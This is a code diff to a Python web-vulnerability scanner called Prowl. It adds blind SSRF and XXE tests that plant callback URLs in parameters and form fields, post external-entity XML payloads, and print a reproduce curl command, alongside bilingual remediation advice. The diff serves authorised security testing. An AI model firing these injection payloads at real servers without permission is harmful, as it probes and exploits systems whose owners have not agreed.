@@ -33,6 +33,7 @@ from tools import (which, _run, nuclei_replay, nuclei_tags, msf_search,
                    msf_enabled, modules_for_cve, modules_for_tech, modules_for_service,
                    login_module_for)
 import msfrpc
+import oob
 
 UA = "Prowl/0.1 (+security-testing)"
 
@@ -501,6 +502,43 @@ GUIDANCE = {
                    "algorithm and pin the expected algorithm server-side, and rotate the key."),
             "fr": ("Signez les jetons avec un secret long et aléatoire (ou des clés asymétriques), rejetez "
                    "l'algorithme « none » et imposez l'algorithme attendu côté serveur, et faites tourner la clé."),
+        },
+    },
+    "ssrf": {
+        "severity": "High",
+        "impact": {
+            "en": ("The server can be made to fetch URLs an attacker chooses. From the server's position "
+                   "that reaches internal services and cloud metadata endpoints a browser never could — "
+                   "a common path to credentials and to the internal network."),
+            "fr": ("On peut forcer le serveur à aller chercher des URL choisies par l'attaquant. Depuis la "
+                   "position du serveur, cela atteint des services internes et des endpoints de métadonnées "
+                   "cloud qu'un navigateur ne peut pas joindre — un chemin classique vers des identifiants et "
+                   "le réseau interne."),
+        },
+        "fix": {
+            "en": ("Do not fetch user-supplied URLs. If you must, allow-list the exact hosts and schemes, "
+                   "resolve and pin the IP, block private and link-local ranges, and never follow redirects."),
+            "fr": ("Ne récupérez pas d'URL fournies par l'utilisateur. Si c'est indispensable, autorisez une "
+                   "liste blanche d'hôtes et de schémas précis, résolvez et figez l'IP, bloquez les plages "
+                   "privées et link-local, et ne suivez jamais les redirections."),
+        },
+    },
+    "xxe": {
+        "severity": "High",
+        "impact": {
+            "en": ("The XML parser resolves external entities, so a submitted document can make the server "
+                   "read local files or call out to internal URLs. It leads to file disclosure and to SSRF "
+                   "from inside the application."),
+            "fr": ("Le parseur XML résout les entités externes : un document soumis peut donc forcer le "
+                   "serveur à lire des fichiers locaux ou à appeler des URL internes. Cela mène à la fuite de "
+                   "fichiers et à du SSRF depuis l'intérieur de l'application."),
+        },
+        "fix": {
+            "en": ("Disable external entities and DTD processing in the XML parser (the secure default of "
+                   "most libraries). Prefer a format without this surface, such as JSON, where possible."),
+            "fr": ("Désactivez les entités externes et le traitement des DTD dans le parseur XML (le réglage "
+                   "sûr par défaut de la plupart des bibliothèques). Préférez un format sans cette surface, "
+                   "comme JSON, quand c'est possible."),
         },
     },
 }
@@ -3353,7 +3391,205 @@ def jwt_analysis(url, probe=None):
     )
 
 
+# ----------------------------------------------------------------------------
+# Out-of-band tests: blind SSRF and blind XXE. These never show in the response;
+# the proof is that the target calls back to Prowl's own /oob listener. A per-test
+# token is planted in the callback URL, with the injection point encoded in the
+# path, so a hit tells us which input reached a server-side fetch or XML parser.
+# ----------------------------------------------------------------------------
+
+_OOB_WAIT = 8.0  # seconds to wait for the target to call back
+_OOB_PARAM_RE = re.compile(r"/[pf]-([^/]+)")
+
+
+def _oob_callback(oob_base, token, marker):
+    """Build the callback URL the target is meant to fetch; the marker rides in the
+    path so the hit reveals which input triggered it."""
+    return f"{oob_base.rstrip('/')}/oob/{token}/{marker}"
+
+
+def _oob_which_input(token):
+    """Read back which injection point a callback came from, if the path carries it."""
+    for h in oob.hits(token):
+        m = _OOB_PARAM_RE.search(h.get("path", "") or "")
+        if m:
+            return m.group(1)
+    return ""
+
+
+def _no_callback_base(lang):
+    return _result(
+        "inconclusive",
+        L(lang,
+          "Prowl could not work out an address the target could call back to, so this out-of-band "
+          "test cannot run here.",
+          "Prowl n'a pas pu déterminer une adresse que la cible pourrait rappeler, ce test hors-bande "
+          "ne peut donc pas s'exécuter ici."),
+    )
+
+
+def _oob_not_confirmed(lang, kind):
+    """No callback arrived. For a blind test that means 'could not confirm', not
+    'safe' — the target may simply have no network route back to Prowl."""
+    return _result(
+        "inconclusive",
+        L(lang,
+          f"No callback reached Prowl within {int(_OOB_WAIT)}s, so blind {kind} is not confirmed here. "
+          "A blind test can only confirm, never rule out: if the target has no network path back to "
+          "Prowl (for example a target on the internet while Prowl is on your LAN), it cannot call back "
+          "even when vulnerable.",
+          f"Aucun rappel n'a atteint Prowl en {int(_OOB_WAIT)}s, donc un {kind} en aveugle n'est pas "
+          "confirmé ici. Un test en aveugle ne peut que confirmer, jamais exclure : si la cible n'a pas de "
+          "route réseau vers Prowl (par exemple une cible sur Internet alors que Prowl est sur ton LAN), "
+          "elle ne peut pas rappeler même si elle est vulnérable."),
+    )
+
+
+# Parameter names that typically carry a URL the server fetches (prioritised, but
+# every present parameter is tried).
+_SSRF_HINT = ("url", "uri", "link", "src", "source", "dest", "destination", "redirect",
+              "next", "callback", "target", "host", "domain", "feed", "page", "path",
+              "u", "image", "img", "load", "fetch", "proxy", "site", "data", "file",
+              "document", "reference", "ref", "open", "api", "webhook", "endpoint")
+
+
+def _ssrf_order(names):
+    """URL-looking parameters first, then the rest; cap the count so a huge query
+    string does not turn one test into dozens of requests."""
+    hinted = [n for n in names if any(h in n.lower() for h in _SSRF_HINT)]
+    rest = [n for n in names if n not in hinted]
+    return (hinted + rest)[:20]
+
+
+def _ssrf_report(lang, where, token):
+    src = (oob.hits(token)[0] or {}).get("source", "")
+    return _result(
+        "present",
+        L(lang,
+          f"The server fetched a URL Prowl planted in {where}: a callback reached Prowl from the target. "
+          "This is server-side request forgery — the server makes requests to URLs the input controls.",
+          f"Le serveur est allé chercher une URL que Prowl a placée dans {where} : un rappel a atteint Prowl "
+          "depuis la cible. C'est du SSRF — le serveur émet des requêtes vers des URL contrôlées par l'entrée."),
+        L(lang,
+          f"Callback received from {src or 'the target'} for token {token}.",
+          f"Rappel reçu depuis {src or 'la cible'} pour le jeton {token}."),
+        explain=L(lang,
+                  f"Prowl placed a unique callback URL in {where} and the server fetched it, so the server "
+                  "can be steered to request internal hosts and cloud metadata the same way.",
+                  f"Prowl a placé une URL de rappel unique dans {where} et le serveur l'a récupérée : on peut "
+                  "donc l'orienter de la même façon vers des hôtes internes et des métadonnées cloud."),
+        **G(lang, "ssrf"),
+    )
+
+
+def ssrf_param(url, probe=None):
+    probe = probe or {}
+    lang = probe.get("_lang", "en")
+    oob_base = probe.get("_oob_base") or ""
+    if not oob_base:
+        return _no_callback_base(lang)
+    p, params = _query_params(url)
+    if not params:
+        return _result("inconclusive", L(lang, "This URL has no query parameters to test.",
+                                         "Cette URL n'a aucun paramètre de requête à tester."))
+    token = oob.new_token()
+    for name in _ssrf_order(list(params)):
+        _send_param(p, params, name, _oob_callback(oob_base, token, f"p-{name}"))
+    if oob.wait_for_hit(token, timeout=_OOB_WAIT):
+        hit = _oob_which_input(token)
+        where = L(lang, f"parameter {hit}", f"le paramètre {hit}") if hit else \
+            L(lang, "a parameter", "un paramètre")
+        return _ssrf_report(lang, where, token)
+    return _oob_not_confirmed(lang, "SSRF")
+
+
+def ssrf_fields(url, probe=None):
+    probe = probe or {}
+    lang = probe.get("_lang", "en")
+    oob_base = probe.get("_oob_base") or ""
+    if not oob_base:
+        return _no_callback_base(lang)
+    action = probe.get("action") or probe.get("page") or url
+    fields = [f for f in (probe.get("fields") or []) if f]
+    if not fields:
+        return _result("inconclusive", L(lang, "This form has no fields to test.",
+                                         "Ce formulaire n'a aucun champ à tester."))
+    token = oob.new_token()
+    for name in _ssrf_order(fields):
+        _send_field(action, probe.get("method"), fields, name,
+                    _oob_callback(oob_base, token, f"f-{name}"))
+    if oob.wait_for_hit(token, timeout=_OOB_WAIT):
+        hit = _oob_which_input(token)
+        where = L(lang, f"field {hit}", f"le champ {hit}") if hit else \
+            L(lang, "a field", "un champ")
+        return _ssrf_report(lang, where, token)
+    return _oob_not_confirmed(lang, "SSRF")
+
+
+# XML bodies that resolve an external entity pointing at the callback. The direct
+# form proves classic XXE; the parameter-entity form catches the blind case where
+# the entity cannot be echoed back.
+def _xxe_direct(cb):
+    return ('<?xml version="1.0" encoding="UTF-8"?>\n'
+            f'<!DOCTYPE prowl [<!ENTITY xxe SYSTEM "{cb}">]>\n'
+            '<prowl>&xxe;</prowl>')
+
+
+def _xxe_param(cb):
+    return ('<?xml version="1.0" encoding="UTF-8"?>\n'
+            f'<!DOCTYPE prowl [<!ENTITY % xxe SYSTEM "{cb}"> %xxe;]>\n'
+            '<prowl>ok</prowl>')
+
+
+def _xxe_post(target, body):
+    try:
+        return requests.post(target, data=body.encode("utf-8"), timeout=15,
+                             headers=_hdrs({"Content-Type": "application/xml"}),
+                             allow_redirects=False)
+    except requests.RequestException:
+        return None
+
+
+def xxe_probe(url, probe=None):
+    probe = probe or {}
+    lang = probe.get("_lang", "en")
+    oob_base = probe.get("_oob_base") or ""
+    if not oob_base:
+        return _no_callback_base(lang)
+    target = probe.get("action") or probe.get("endpoint") or probe.get("page") or url
+    token = oob.new_token()
+    _xxe_post(target, _xxe_direct(_oob_callback(oob_base, token, "d")))
+    _xxe_post(target, _xxe_param(_oob_callback(oob_base, token, "p")))
+    if oob.wait_for_hit(token, timeout=_OOB_WAIT):
+        src = (oob.hits(token)[0] or {}).get("source", "")
+        return _result(
+            "present",
+            L(lang,
+              "The XML parser resolved an external entity Prowl supplied: the server fetched the callback "
+              "URL from inside a submitted document. This is XXE — external entities are processed.",
+              "Le parseur XML a résolu une entité externe fournie par Prowl : le serveur a récupéré l'URL de "
+              "rappel depuis un document soumis. C'est du XXE — les entités externes sont traitées."),
+            L(lang, f"Callback received from {src or 'the target'} for token {token}.",
+              f"Rappel reçu depuis {src or 'la cible'} pour le jeton {token}."),
+            reproduce=_repro(["curl", "-X", "POST", "-H", "Content-Type: application/xml",
+                              "--data-binary", _xxe_direct(_oob_callback(oob_base, token, "d")), target]),
+            explain=L(lang,
+                      "Prowl posted an XML document whose DOCTYPE declares an external entity pointing at a "
+                      "unique callback URL. The server resolved it and fetched the URL, which proves external "
+                      "entities are processed — the same mechanism reads local files and reaches internal URLs.",
+                      "Prowl a envoyé un document XML dont le DOCTYPE déclare une entité externe pointant vers "
+                      "une URL de rappel unique. Le serveur l'a résolue et a récupéré l'URL, ce qui prouve que "
+                      "les entités externes sont traitées — le même mécanisme lit des fichiers locaux et atteint "
+                      "des URL internes."),
+            **G(lang, "xxe"),
+        )
+    return _oob_not_confirmed(lang, "XXE")
+
+
 RUNNERS = {
+    ("query_param", "ssrf_param"): ssrf_param,
+    ("form", "ssrf_fields"): ssrf_fields,
+    ("xxe", "xxe_probe"): xxe_probe,
     ("query_param", "reflection_check"): reflection_check,
     ("service_cve", "cve_exploit"): cve_exploit,
     ("service_cve", "cred_test"): cred_test,
@@ -3407,6 +3643,9 @@ def runnable_now():
         ("query_param", "path_traversal"),
         ("query_param", "ssti_param"),
         ("query_param", "open_redirect"),
+        ("query_param", "ssrf_param"),
+        ("form", "ssrf_fields"),
+        ("xxe", "xxe_probe"),
         ("form", "cmdi_fields"),
         ("form", "path_traversal_fields"),
         ("form", "ssti_fields"),
@@ -3451,7 +3690,8 @@ def runnable_now():
     return caps
 
 
-def run_test(finding_type, attack_id, url, probe=None, level=2, lang="en", auth=None):
+def run_test(finding_type, attack_id, url, probe=None, level=2, lang="en", auth=None,
+             oob_base=""):
     lang = "fr" if lang == "fr" else "en"
     fn = RUNNERS.get((finding_type, attack_id))
     if not fn:
@@ -3460,6 +3700,7 @@ def run_test(finding_type, attack_id, url, probe=None, level=2, lang="en", auth=
     opts = dict(probe or {})
     opts["_level"] = max(1, min(5, int(level or 2)))  # sqlmap level, clamped 1-5
     opts["_lang"] = lang
+    opts["_oob_base"] = oob_base or ""  # callback base for out-of-band tests (SSRF/XXE)
     token = _AUTH.set(_normalize_auth(auth))
     try:
         return fn(url, opts)
